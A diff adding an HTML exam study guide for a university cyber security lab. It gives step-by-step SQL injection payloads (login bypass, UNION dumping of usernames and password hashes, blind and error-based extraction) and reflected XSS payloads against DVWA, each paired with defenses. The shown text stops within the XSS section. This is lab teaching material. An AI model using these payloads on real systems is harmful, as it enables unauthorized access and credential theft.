@@ -1,0 +1,1671 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Cyber Security Lab Exam — Complete Study Guide</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;600&family=Syne:wght@400;600;700;800&family=Inter:wght@400;500;600&display=swap');
+
+  :root {
+    --bg: #0c0e13;
+    --surface: #13161e;
+    --surface2: #1a1e28;
+    --border: #252a38;
+    --border2: #2e3548;
+    --accent: #4f8ef7;
+    --accent2: #7c5cfc;
+    --green: #27c97a;
+    --red: #f05a5a;
+    --amber: #f5a623;
+    --teal: #2dcec8;
+    --pink: #f06292;
+    --text: #e8ecf4;
+    --muted: #6b7696;
+    --muted2: #9ba3c0;
+    --code-bg: #0a0c12;
+  }
+
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Inter', sans-serif;
+    font-size: 15px;
+    line-height: 1.75;
+  }
+
+  /* === HEADER === */
+  .hero {
+    background: linear-gradient(135deg, #0c0e13 0%, #111522 50%, #0d1120 100%);
+    border-bottom: 1px solid var(--border);
+    padding: 60px 40px 50px;
+    position: relative;
+    overflow: hidden;
+  }
+  .hero::before {
+    content: '';
+    position: absolute;
+    top: -80px; right: -80px;
+    width: 320px; height: 320px;
+    background: radial-gradient(circle, rgba(79,142,247,0.08) 0%, transparent 70%);
+    border-radius: 50%;
+  }
+  .hero::after {
+    content: '';
+    position: absolute;
+    bottom: -60px; left: 20%;
+    width: 200px; height: 200px;
+    background: radial-gradient(circle, rgba(124,92,252,0.07) 0%, transparent 70%);
+    border-radius: 50%;
+  }
+  .hero-tag {
+    display: inline-flex;
+    align-items: center;
+    gap: 8px;
+    background: rgba(79,142,247,0.1);
+    border: 1px solid rgba(79,142,247,0.25);
+    color: var(--accent);
+    font-size: 11px;
+    font-weight: 600;
+    letter-spacing: 1.5px;
+    text-transform: uppercase;
+    padding: 5px 14px;
+    border-radius: 20px;
+    margin-bottom: 20px;
+  }
+  .hero h1 {
+    font-family: 'Syne', sans-serif;
+    font-size: 44px;
+    font-weight: 800;
+    line-height: 1.1;
+    color: #fff;
+    margin-bottom: 16px;
+  }
+  .hero h1 span { color: var(--accent); }
+  .hero p {
+    color: var(--muted2);
+    font-size: 15px;
+    max-width: 600px;
+    margin-bottom: 24px;
+  }
+  .hero-chips { display: flex; flex-wrap: wrap; gap: 8px; }
+  .chip {
+    font-size: 12px;
+    padding: 4px 12px;
+    border-radius: 20px;
+    font-weight: 500;
+  }
+  .chip-blue { background: rgba(79,142,247,0.12); color: #7ab3fa; border: 1px solid rgba(79,142,247,0.2); }
+  .chip-green { background: rgba(39,201,122,0.1); color: #4de89a; border: 1px solid rgba(39,201,122,0.2); }
+  .chip-amber { background: rgba(245,166,35,0.1); color: #f9bf5c; border: 1px solid rgba(245,166,35,0.2); }
+  .chip-purple { background: rgba(124,92,252,0.1); color: #a387ff; border: 1px solid rgba(124,92,252,0.2); }
+  .chip-red { background: rgba(240,90,90,0.1); color: #f78080; border: 1px solid rgba(240,90,90,0.2); }
+  .chip-teal { background: rgba(45,206,200,0.1); color: #52e4de; border: 1px solid rgba(45,206,200,0.2); }
+
+  /* === LAYOUT === */
+  .container { max-width: 1040px; margin: 0 auto; padding: 0 32px; }
+
+  /* === TOC === */
+  .toc {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 16px;
+    padding: 28px 32px;
+    margin: 40px 0;
+  }
+  .toc-title {
+    font-family: 'Syne', sans-serif;
+    font-size: 13px;
+    font-weight: 700;
+    letter-spacing: 1.2px;
+    text-transform: uppercase;
+    color: var(--muted);
+    margin-bottom: 16px;
+  }
+  .toc-grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(220px, 1fr)); gap: 8px; }
+  .toc-item {
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    padding: 10px 14px;
+    border-radius: 10px;
+    border: 1px solid var(--border);
+    background: var(--surface2);
+    text-decoration: none;
+    color: var(--muted2);
+    font-size: 13px;
+    transition: all 0.2s;
+  }
+  .toc-item:hover { border-color: var(--accent); color: var(--accent); background: rgba(79,142,247,0.05); }
+  .toc-num { font-family: 'JetBrains Mono', monospace; font-size: 10px; color: var(--muted); min-width: 20px; }
+
+  /* === SECTION === */
+  .section { margin: 50px 0; }
+  .section-header {
+    display: flex;
+    align-items: center;
+    gap: 14px;
+    margin-bottom: 28px;
+    padding-bottom: 16px;
+    border-bottom: 1px solid var(--border);
+  }
+  .section-icon {
+    width: 40px; height: 40px;
+    border-radius: 10px;
+    display: flex; align-items: center; justify-content: center;
+    font-size: 18px;
+    flex-shrink: 0;
+  }
+  .section-icon.sql { background: rgba(240,90,90,0.12); }
+  .section-icon.xss { background: rgba(245,166,35,0.12); }
+  .section-icon.ws { background: rgba(45,206,200,0.12); }
+  .section-icon.other { background: rgba(124,92,252,0.12); }
+  .section-icon.viva { background: rgba(39,201,122,0.12); }
+  .section-meta { flex: 1; }
+  .section-label { font-size: 11px; font-weight: 600; text-transform: uppercase; letter-spacing: 1px; color: var(--muted); margin-bottom: 3px; }
+  .section-title { font-family: 'Syne', sans-serif; font-size: 22px; font-weight: 700; color: #fff; }
+
+  /* === QUESTION BLOCK === */
+  .q-block {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 16px;
+    margin-bottom: 24px;
+    overflow: hidden;
+  }
+  .q-header {
+    display: flex;
+    align-items: flex-start;
+    gap: 16px;
+    padding: 20px 24px;
+    border-bottom: 1px solid var(--border);
+    background: var(--surface2);
+  }
+  .q-badge {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 10px;
+    font-weight: 600;
+    padding: 4px 10px;
+    border-radius: 6px;
+    white-space: nowrap;
+    margin-top: 2px;
+  }
+  .q-badge.high { background: rgba(240,90,90,0.15); color: #f78080; border: 1px solid rgba(240,90,90,0.25); }
+  .q-badge.med { background: rgba(245,166,35,0.12); color: #f9bf5c; border: 1px solid rgba(245,166,35,0.2); }
+  .q-badge.low { background: rgba(107,118,150,0.12); color: var(--muted2); border: 1px solid var(--border); }
+  .q-question { font-size: 15px; font-weight: 500; color: var(--text); line-height: 1.5; }
+  .q-body { padding: 24px; }
+
+  /* === STEPS === */
+  .steps { display: flex; flex-direction: column; gap: 20px; }
+  .step {
+    display: flex;
+    gap: 16px;
+    align-items: flex-start;
+  }
+  .step-num {
+    width: 28px; height: 28px;
+    border-radius: 50%;
+    background: rgba(79,142,247,0.12);
+    border: 1px solid rgba(79,142,247,0.25);
+    color: var(--accent);
+    font-size: 12px;
+    font-weight: 600;
+    display: flex; align-items: center; justify-content: center;
+    flex-shrink: 0;
+    margin-top: 3px;
+    font-family: 'JetBrains Mono', monospace;
+  }
+  .step-content { flex: 1; }
+  .step-title { font-weight: 600; font-size: 14px; color: var(--text); margin-bottom: 6px; }
+  .step-desc { color: var(--muted2); font-size: 14px; line-height: 1.65; margin-bottom: 10px; }
+
+  /* === CODE === */
+  .code-block {
+    background: var(--code-bg);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    overflow: hidden;
+    margin: 10px 0;
+  }
+  .code-label {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding: 8px 14px;
+    background: rgba(255,255,255,0.03);
+    border-bottom: 1px solid var(--border);
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 11px;
+    color: var(--muted);
+  }
+  .code-label .dots { display: flex; gap: 5px; }
+  .code-label .dot { width: 10px; height: 10px; border-radius: 50%; }
+  .code-label .dot:nth-child(1) { background: #f05a5a44; }
+  .code-label .dot:nth-child(2) { background: #f5a62344; }
+  .code-label .dot:nth-child(3) { background: #27c97a44; }
+  pre {
+    padding: 16px 18px;
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 13px;
+    line-height: 1.75;
+    color: var(--text);
+    overflow-x: auto;
+    white-space: pre;
+  }
+  .kw { color: #c792ea; }
+  .str { color: #c3e88d; }
+  .cmt { color: #546e7a; font-style: italic; }
+  .fn { color: #82aaff; }
+  .op { color: #89ddff; }
+  .val { color: #f78c6c; }
+  .tag-c { color: #f07178; }
+  .attr { color: #ffcb6b; }
+  .hl { background: rgba(79,142,247,0.1); border-left: 2px solid var(--accent); display: block; margin: 0 -18px; padding: 0 16px 0 16px; }
+
+  /* === INLINE CODE === */
+  code {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 12px;
+    background: rgba(255,255,255,0.07);
+    border: 1px solid var(--border2);
+    padding: 2px 7px;
+    border-radius: 5px;
+    color: #c3e88d;
+  }
+
+  /* === ALERT BOXES === */
+  .alert {
+    border-radius: 10px;
+    padding: 14px 16px;
+    margin: 14px 0;
+    font-size: 13.5px;
+    line-height: 1.6;
+    display: flex;
+    gap: 10px;
+    align-items: flex-start;
+  }
+  .alert-icon { font-size: 15px; flex-shrink: 0; margin-top: 1px; }
+  .alert.info { background: rgba(79,142,247,0.08); border: 1px solid rgba(79,142,247,0.2); color: #9fc3fb; }
+  .alert.success { background: rgba(39,201,122,0.08); border: 1px solid rgba(39,201,122,0.2); color: #62e29c; }
+  .alert.warn { background: rgba(245,166,35,0.08); border: 1px solid rgba(245,166,35,0.2); color: #f9bf5c; }
+  .alert.danger { background: rgba(240,90,90,0.08); border: 1px solid rgba(240,90,90,0.2); color: #f88; }
+
+  /* === PAYLOAD TABLE === */
+  .payload-table {
+    width: 100%;
+    border-collapse: collapse;
+    margin: 14px 0;
+    font-size: 13px;
+  }
+  .payload-table th {
+    text-align: left;
+    padding: 10px 14px;
+    background: rgba(255,255,255,0.04);
+    border: 1px solid var(--border);
+    color: var(--muted);
+    font-size: 11px;
+    text-transform: uppercase;
+    letter-spacing: 0.8px;
+    font-weight: 600;
+  }
+  .payload-table td {
+    padding: 10px 14px;
+    border: 1px solid var(--border);
+    color: var(--muted2);
+    vertical-align: top;
+  }
+  .payload-table td code { font-size: 12px; }
+  .payload-table tr:hover td { background: rgba(255,255,255,0.02); }
+
+  /* === DEFENSE BOX === */
+  .defense {
+    background: rgba(39,201,122,0.05);
+    border: 1px solid rgba(39,201,122,0.2);
+    border-radius: 12px;
+    padding: 16px 20px;
+    margin-top: 16px;
+  }
+  .defense-title {
+    font-size: 12px;
+    font-weight: 600;
+    text-transform: uppercase;
+    letter-spacing: 1px;
+    color: var(--green);
+    margin-bottom: 10px;
+  }
+  .defense ul { padding-left: 18px; }
+  .defense li { color: #62e29c; font-size: 13.5px; margin-bottom: 5px; }
+
+  /* === DIVIDER === */
+  .divider { border: none; border-top: 1px solid var(--border); margin: 40px 0; }
+
+  /* === VIVA === */
+  .viva-grid { display: flex; flex-direction: column; gap: 16px; }
+  .viva-card {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 14px;
+    overflow: hidden;
+  }
+  .viva-q {
+    padding: 16px 20px;
+    font-weight: 500;
+    font-size: 14px;
+    color: #fff;
+    background: var(--surface2);
+    border-bottom: 1px solid var(--border);
+    display: flex;
+    gap: 12px;
+    align-items: flex-start;
+  }
+  .viva-q-icon { color: var(--accent); font-family: 'JetBrains Mono', monospace; font-size: 11px; font-weight: 700; padding-top: 2px; }
+  .viva-a {
+    padding: 16px 20px;
+    color: var(--muted2);
+    font-size: 14px;
+    line-height: 1.7;
+  }
+
+  /* === FOOTER === */
+  .footer {
+    margin-top: 60px;
+    padding: 30px 40px;
+    border-top: 1px solid var(--border);
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    flex-wrap: wrap;
+    gap: 12px;
+  }
+  .footer-left { font-size: 13px; color: var(--muted); }
+  .footer-left strong { color: var(--muted2); }
+  .footer-right {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 11px;
+    color: var(--muted);
+    background: rgba(79,142,247,0.08);
+    border: 1px solid rgba(79,142,247,0.15);
+    padding: 6px 14px;
+    border-radius: 20px;
+  }
+
+  /* === WIRESHARK FILTER CARDS === */
+  .filter-grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(220px, 1fr)); gap: 10px; margin: 14px 0; }
+  .filter-card {
+    background: var(--surface2);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    padding: 14px;
+  }
+  .filter-name { font-size: 11px; text-transform: uppercase; letter-spacing: 0.8px; color: var(--muted); margin-bottom: 6px; font-weight: 600; }
+  .filter-val { font-family: 'JetBrains Mono', monospace; font-size: 12px; color: var(--teal); }
+  .filter-desc { font-size: 12px; color: var(--muted); margin-top: 5px; }
+</style>
+</head>
+<body>
+
+<!-- HERO -->
+<div class="hero">
+  <div class="hero-tag">23CP310P · PDEU · Cyber Security</div>
+  <h1>Complete <span>Exam</span> Study Guide</h1>
+  <p>Every expected task solved step-by-step with exact payloads, Burp Suite commands, Wireshark filters, and viva answers. Zero ambiguity — walk in and execute.</p>
+  <div class="hero-chips">
+    <span class="chip chip-red">SQL Injection</span>
+    <span class="chip chip-amber">XSS</span>
+    <span class="chip chip-teal">Wireshark</span>
+    <span class="chip chip-blue">Burp Suite</span>
+    <span class="chip chip-green">XAMPP</span>
+    <span class="chip chip-purple">Viva Q&amp;A</span>
+  </div>
+</div>
+
+<div class="container">
+
+  <!-- TOC -->
+  <div class="toc">
+    <div class="toc-title">Table of Contents</div>
+    <div class="toc-grid">
+      <a href="#sql" class="toc-item"><span class="toc-num">01</span> SQL Injection (4 types)</a>
+      <a href="#xss" class="toc-item"><span class="toc-num">02</span> XSS Attacks (3 types)</a>
+      <a href="#wireshark" class="toc-item"><span class="toc-num">03</span> Wireshark Detection</a>
+      <a href="#other" class="toc-item"><span class="toc-num">04</span> Other Attacks</a>
+      <a href="#viva" class="toc-item"><span class="toc-num">05</span> Viva Questions</a>
+      <a href="#cheatsheet" class="toc-item"><span class="toc-num">06</span> Payload Cheat Sheet</a>
+    </div>
+  </div>
+
+  <!-- ===================== SECTION 1: SQL INJECTION ===================== -->
+  <div class="section" id="sql">
+    <div class="section-header">
+      <div class="section-icon sql">🔴</div>
+      <div class="section-meta">
+        <div class="section-label">Section 01</div>
+        <div class="section-title">SQL Injection</div>
+      </div>
+      <span class="chip chip-red">Most Likely in Exam</span>
+    </div>
+
+    <div class="alert info"><span class="alert-icon">ℹ</span><div><strong>What is SQL Injection?</strong> SQL Injection (SQLi) is an attack where malicious SQL code is inserted into input fields to manipulate the backend database query. It allows attackers to bypass authentication, extract data, modify records, or even drop tables. It is the #1 web vulnerability in OWASP Top 10.</div></div>
+
+    <!-- Q1: Login Bypass -->
+    <div class="q-block">
+      <div class="q-header">
+        <span class="q-badge high">VERY LIKELY</span>
+        <div class="q-question">Task Q1 — Perform login bypass using SQL injection. Access the admin account without knowing the password.</div>
+      </div>
+      <div class="q-body">
+        <div class="steps">
+          <div class="step">
+            <div class="step-num">1</div>
+            <div class="step-content">
+              <div class="step-title">Start XAMPP and launch the vulnerable web app</div>
+              <div class="step-desc">Open XAMPP Control Panel → Start <strong>Apache</strong> and <strong>MySQL</strong>. Open browser and go to the vulnerable webapp (e.g., DVWA or the one provided). Navigate to the <strong>SQL Injection</strong> page or Login page.</div>
+              <div class="alert warn"><span class="alert-icon">⚡</span>In DVWA: set Security Level to <strong>Low</strong> before starting. Go to DVWA Security → Low → Submit.</div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">2</div>
+            <div class="step-content">
+              <div class="step-title">Open Burp Suite and configure browser proxy</div>
+              <div class="step-desc">Open Burp Suite → Proxy tab → Intercept is ON. In browser settings, set proxy to <strong>127.0.0.1 : 8080</strong>. Now every HTTP request will be captured by Burp.</div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">3</div>
+            <div class="step-content">
+              <div class="step-title">Inject the classic login bypass payload</div>
+              <div class="step-desc">In the Username field, type the following payload. Password can be anything (e.g., <code>abc</code>).</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>SQL Login Bypass Payload</div>
+                <pre><span class="cmt">-- PAYLOAD for Username field --</span>
+<span class="hl"><span class="str">admin' --</span></span>
+<span class="cmt">-- OR use --</span>
+<span class="hl"><span class="str">' OR 1=1 --</span></span>
+<span class="cmt">-- OR use --</span>
+<span class="hl"><span class="str">admin'#</span></span>
+<span class="cmt">-- The # symbol also comments out the rest of the SQL query in MySQL</span></pre>
+              </div>
+              <div class="alert success"><span class="alert-icon">✓</span><div><strong>Why this works:</strong> The original SQL query is:<br><code>SELECT * FROM users WHERE username='INPUT' AND password='INPUT'</code><br>After injection it becomes:<br><code>SELECT * FROM users WHERE username='admin' --' AND password='anything'</code><br>The <code>--</code> comments out the password check entirely!</div></div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">4</div>
+            <div class="step-content">
+              <div class="step-title">Verify in Burp Suite (intercept the request)</div>
+              <div class="step-desc">Submit the form. Burp intercepts the POST request. You will see the payload encoded in the request body. Click <strong>Forward</strong> to send it to the server.</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Burp Suite — Intercepted POST Request</div>
+                <pre><span class="kw">POST</span> /dvwa/login.php <span class="op">HTTP/1.1</span>
+<span class="attr">Host:</span> <span class="val">localhost</span>
+<span class="attr">Content-Type:</span> <span class="val">application/x-www-form-urlencoded</span>
+
+<span class="hl"><span class="fn">username</span><span class="op">=</span><span class="str">admin%27+--+</span><span class="op">&</span><span class="fn">password</span><span class="op">=</span><span class="str">abc</span><span class="op">&</span><span class="fn">Login</span><span class="op">=</span><span class="str">Login</span></span></pre>
+              </div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">5</div>
+            <div class="step-content">
+              <div class="step-title">Show the examiner the successful login</div>
+              <div class="step-desc">You will be logged in as admin without the correct password. The page will show "Welcome admin" or the admin dashboard. <strong>Point this out to the examiner clearly.</strong></div>
+            </div>
+          </div>
+        </div>
+        <div class="defense">
+          <div class="defense-title">✓ Defense / Solution (must mention in exam)</div>
+          <ul>
+            <li>Use <strong>Prepared Statements / Parameterized Queries</strong> — never concatenate user input directly into SQL</li>
+            <li>Example: <code>$stmt = $pdo->prepare("SELECT * FROM users WHERE username=? AND password=?");</code></li>
+            <li>Use <strong>Input Validation</strong> and whitelist allowed characters</li>
+            <li>Implement <strong>Web Application Firewall (WAF)</strong> to detect SQLi patterns</li>
+          </ul>
+        </div>
+      </div>
+    </div>
+
+    <!-- Q2: UNION-based -->
+    <div class="q-block">
+      <div class="q-header">
+        <span class="q-badge high">VERY LIKELY</span>
+        <div class="q-question">Task Q2 — UNION-based SQL injection to extract database tables or user credentials.</div>
+      </div>
+      <div class="q-body">
+        <div class="steps">
+          <div class="step">
+            <div class="step-num">1</div>
+            <div class="step-content">
+              <div class="step-title">Find the injection point</div>
+              <div class="step-desc">In DVWA → SQL Injection page, there is a User ID input field. Enter <code>1</code> and observe the result — it shows a user. This is our injection point.</div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">2</div>
+            <div class="step-content">
+              <div class="step-title">Determine number of columns</div>
+              <div class="step-desc">Try ORDER BY to find how many columns the query returns. Increment the number until you get an error.</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Step 2 — Find column count</div>
+                <pre><span class="cmt">-- Try these one by one in the User ID field --</span>
+<span class="str">1 ORDER BY 1--</span>   <span class="cmt">→ works</span>
+<span class="str">1 ORDER BY 2--</span>   <span class="cmt">→ works</span>
+<span class="hl"><span class="str">1 ORDER BY 3--</span>   <span class="cmt">→ ERROR = query has 2 columns</span></span></pre>
+              </div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">3</div>
+            <div class="step-content">
+              <div class="step-title">Find which column is displayed (UNION SELECT NULL)</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Step 3 — Identify visible columns</div>
+                <pre><span class="hl"><span class="str">1 UNION SELECT NULL, NULL--</span></span>
+<span class="cmt">-- Then test which ones show on page --</span>
+<span class="str">1 UNION SELECT 'col1', 'col2'--</span>
+<span class="cmt">-- Whatever shows on page = that column is visible to us</span></pre>
+              </div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">4</div>
+            <div class="step-content">
+              <div class="step-title">Extract database name and all table names</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Step 4 — Extract database info</div>
+                <pre><span class="cmt">-- Get current database name --</span>
+<span class="hl"><span class="str">1 UNION SELECT database(), NULL--</span></span>
+
+<span class="cmt">-- Get ALL table names from the current database --</span>
+<span class="hl"><span class="str">1 UNION SELECT table_name, NULL FROM information_schema.tables WHERE table_schema=database()--</span></span>
+
+<span class="cmt">-- Get column names from 'users' table --</span>
+<span class="hl"><span class="str">1 UNION SELECT column_name, NULL FROM information_schema.columns WHERE table_name='users'--</span></span></pre>
+              </div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">5</div>
+            <div class="step-content">
+              <div class="step-title">Dump all usernames and passwords</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Step 5 — Dump credentials</div>
+                <pre><span class="hl"><span class="str">1 UNION SELECT user, password FROM users--</span></span>
+<span class="cmt">-- This will dump ALL usernames and their hashed passwords</span>
+<span class="cmt">-- Show this output to the examiner as proof of attack</span></pre>
+              </div>
+              <div class="alert success"><span class="alert-icon">✓</span>The page will now display all usernames and MD5 hashed passwords from the database. Point this out clearly to the examiner.</div>
+            </div>
+          </div>
+        </div>
+        <div class="defense">
+          <div class="defense-title">✓ Defense / Solution</div>
+          <ul>
+            <li>Use <strong>Prepared Statements</strong> — parameterized queries prevent UNION injection</li>
+            <li><strong>Least Privilege Principle</strong> — DB user should NOT have access to <code>information_schema</code></li>
+            <li><strong>Input sanitization</strong> — reject or escape quotes, UNION, SELECT keywords</li>
+            <li>Use an <strong>ORM</strong> (Object Relational Mapper) that handles queries safely</li>
+          </ul>
+        </div>
+      </div>
+    </div>
+
+    <!-- Q3: Blind SQLi -->
+    <div class="q-block">
+      <div class="q-header">
+        <span class="q-badge med">LIKELY</span>
+        <div class="q-question">Task Q3 — Blind SQL injection: determine if injection is possible using true/false conditions (no data shown in response).</div>
+      </div>
+      <div class="q-body">
+        <div class="steps">
+          <div class="step">
+            <div class="step-num">1</div>
+            <div class="step-content">
+              <div class="step-title">Identify a blind injection point</div>
+              <div class="step-desc">In DVWA → SQL Injection (Blind) page. The page only says "User ID exists" or "User ID is MISSING" — no actual data is shown. This is a blind scenario.</div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">2</div>
+            <div class="step-content">
+              <div class="step-title">Test with boolean TRUE and FALSE conditions</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Boolean-Based Blind SQLi Payloads</div>
+                <pre><span class="cmt">-- TRUE condition → page says "User exists"</span>
+<span class="hl"><span class="str">1' AND 1=1 --</span></span>
+
+<span class="cmt">-- FALSE condition → page says "User MISSING"</span>
+<span class="hl"><span class="str">1' AND 1=2 --</span></span>
+
+<span class="cmt">-- If behavior differs between these two → injection exists!</span></pre>
+              </div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">3</div>
+            <div class="step-content">
+              <div class="step-title">Extract data character by character</div>
+              <div class="step-desc">Since no data is shown, we infer information based on true/false response. We guess the database name one letter at a time.</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Extracting DB name char by char</div>
+                <pre><span class="cmt">-- Does database name start with 'd'?</span>
+<span class="hl"><span class="str">1' AND SUBSTRING(database(),1,1)='d' --</span></span>
+
+<span class="cmt">-- Is first char of DB name between 'a' and 'm'?</span>
+<span class="str">1' AND ASCII(SUBSTRING(database(),1,1)) > 97 --</span>
+
+<span class="cmt">-- Full DB name extraction (example: 'dvwa')</span>
+<span class="str">1' AND SUBSTRING(database(),1,4)='dvwa' --</span>
+<span class="cmt">-- If TRUE → database name is 'dvwa'</span></pre>
+              </div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">4</div>
+            <div class="step-content">
+              <div class="step-title">Use Burp Suite Intruder to automate (if time permits)</div>
+              <div class="step-desc">Right-click the request in Burp → Send to Intruder → Set the character position as payload position → Use character list as payloads → Run attack and observe which character returns a TRUE response.</div>
+            </div>
+          </div>
+        </div>
+        <div class="defense">
+          <div class="defense-title">✓ Defense / Solution</div>
+          <ul>
+            <li><strong>Prepared Statements</strong> prevent all boolean-based blind injection</li>
+            <li><strong>Generic error messages</strong> — never reveal "User exists" / "User missing" based on DB result</li>
+            <li><strong>Rate limiting</strong> to prevent automated character-by-character brute-forcing</li>
+          </ul>
+        </div>
+      </div>
+    </div>
+
+    <!-- Q4: Error-based -->
+    <div class="q-block">
+      <div class="q-header">
+        <span class="q-badge med">POSSIBLE</span>
+        <div class="q-question">Task Q4 — Error-based SQL injection: extract database version and table names via triggered SQL errors.</div>
+      </div>
+      <div class="q-body">
+        <div class="steps">
+          <div class="step">
+            <div class="step-num">1</div>
+            <div class="step-content">
+              <div class="step-title">Trigger an SQL error first</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Step 1 — Trigger SQL error</div>
+                <pre><span class="cmt">-- Type a single quote in any input field --</span>
+<span class="hl"><span class="str">'</span></span>
+<span class="cmt">-- If the page shows a MySQL error → error-based SQLi is possible</span>
+<span class="cmt">-- Error example: You have an error in your SQL syntax...</span></pre>
+              </div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">2</div>
+            <div class="step-content">
+              <div class="step-title">Extract database version using EXTRACTVALUE</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Step 2 — Extract DB version via error</div>
+                <pre><span class="hl"><span class="str">1' AND EXTRACTVALUE(1, CONCAT(0x7e, version())) --</span></span>
+<span class="cmt">-- Error will contain: XPATH syntax error: '~8.0.30' (that's the DB version)</span>
+
+<span class="cmt">-- OR using UpdateXML --</span>
+<span class="hl"><span class="str">1' AND UPDATEXML(1, CONCAT(0x7e, database()), 1) --</span></span>
+<span class="cmt">-- Error will contain: XPATH syntax error: '~dvwa' (current database name)</span></pre>
+              </div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">3</div>
+            <div class="step-content">
+              <div class="step-title">Extract table names via error</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Step 3 — Get table names</div>
+                <pre><span class="hl"><span class="str">1' AND EXTRACTVALUE(1, CONCAT(0x7e, (SELECT table_name FROM information_schema.tables WHERE table_schema=database() LIMIT 0,1))) --</span></span>
+<span class="cmt">-- Increment LIMIT offset to get next table: LIMIT 1,1 → LIMIT 2,1 etc.</span></pre>
+              </div>
+            </div>
+          </div>
+        </div>
+        <div class="defense">
+          <div class="defense-title">✓ Defense / Solution</div>
+          <ul>
+            <li><strong>Disable detailed SQL error messages</strong> in production — use generic error pages</li>
+            <li>Set <code>display_errors = Off</code> in PHP's php.ini</li>
+            <li><strong>Prepared Statements</strong> again prevent the injection itself</li>
+          </ul>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <hr class="divider">
+
+  <!-- ===================== SECTION 2: XSS ===================== -->
+  <div class="section" id="xss">
+    <div class="section-header">
+      <div class="section-icon xss">🟡</div>
+      <div class="section-meta">
+        <div class="section-label">Section 02</div>
+        <div class="section-title">Cross-Site Scripting (XSS)</div>
+      </div>
+      <span class="chip chip-amber">Most Likely in Exam</span>
+    </div>
+
+    <div class="alert info"><span class="alert-icon">ℹ</span><div><strong>What is XSS?</strong> Cross-Site Scripting (XSS) is an attack where an attacker injects malicious JavaScript into web pages viewed by other users. The browser of the victim executes the script. Types: Reflected (non-persistent), Stored (persistent), and DOM-based.</div></div>
+
+    <!-- Q5: Reflected XSS -->
+    <div class="q-block">
+      <div class="q-header">
+        <span class="q-badge high">VERY LIKELY</span>
+        <div class="q-question">Task Q5 — Reflected XSS: inject a script into a search/input field that triggers an alert box.</div>
+      </div>
+      <div class="q-body">
+        <div class="steps">
+          <div class="step">
+            <div class="step-num">1</div>
+            <div class="step-content">
+              <div class="step-title">Go to DVWA → XSS (Reflected) section</div>
+              <div class="step-desc">Security Level: Low. You will see a "What's your name?" input field. The name you enter gets reflected back on the page. This is the injection point.</div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">2</div>
+            <div class="step-content">
+              <div class="step-title">Inject a basic XSS payload</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Basic XSS Payload — Reflected</div>
+                <pre><span class="cmt">-- Type this in the "What's your name?" field --</span>
+<span class="hl"><span class="tag-c">&lt;script&gt;</span><span class="fn">alert</span>(<span class="str">'XSS'</span>)<span class="tag-c">&lt;/script&gt;</span></span>
+
+<span class="cmt">-- OR use this alternative --</span>
+<span class="tag-c">&lt;script&gt;</span><span class="fn">alert</span>(<span class="val">document.cookie</span>)<span class="tag-c">&lt;/script&gt;</span>
+
+<span class="cmt">-- Bypass payload (if basic is filtered) --</span>
+<span class="tag-c">&lt;img</span> <span class="attr">src=</span><span class="str">x</span> <span class="attr">onerror=</span><span class="str">"alert('XSS')"</span><span class="tag-c">&gt;</span></pre>
+              </div>
+              <div class="alert success"><span class="alert-icon">✓</span>Click Submit. An alert box with "XSS" will pop up in the browser. This proves the script was executed. Show this to the examiner.</div>
